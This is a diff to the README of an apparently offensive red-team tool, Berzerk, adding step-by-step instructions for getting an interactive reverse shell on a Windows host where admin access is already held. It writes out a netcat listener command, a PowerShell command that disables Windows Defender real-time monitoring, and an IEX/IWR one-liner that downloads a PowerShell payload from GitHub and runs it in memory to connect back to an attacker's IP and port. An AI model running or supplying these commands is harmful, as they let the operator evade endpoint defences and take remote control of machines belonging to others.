@@ -25,11 +25,15 @@
 ***
 ## Instructions to run the Interactive shell 
 
-As the tool has been developed for post-exploitation red team purposes we assume you already have the admin access before you setup the initial payload and you have spawned a non-interactive shell with admin rights.
+> As the tool has been developed for post-exploitation red team purposes we assume you already have the admin access before you setup the initial payload and you have spawned a non-interactive shell with admin rights.
 
-For spawning an interactive shell we'll use the payload `berzerker.ps1` which is a combination of Power-shell and C# 
+For spawning an interactive shell we'll use the payload `berzerker.ps1` which is a combination of Power-shell and C#.
+ 
+* We'll use netcat for listening to the incoming connection and open a interactive shell. Open a terminal on your Kali machine and run `stty raw -echo; (stty size; cat) | nc -lvnp PORT`. This will start up your listener.
 
 * While in the initial session execute the following command to turn off windows defender `Set-MpPreference -DisableRealtimeMonitoring $true`. This will turn the windows defender off while we setup our next payload.
+
+* Now in the initial session which you already have execute the following command `IEX(IWR https://raw.githubusercontent.com/anonymous300502/Berzerk/main/berzerker.ps1 -UseBasicParsing); Invoke-dopeboiShell IP PORT`. This will download the payload and run it and you'll receive an interactive shell in your terminal.
 
 
 	
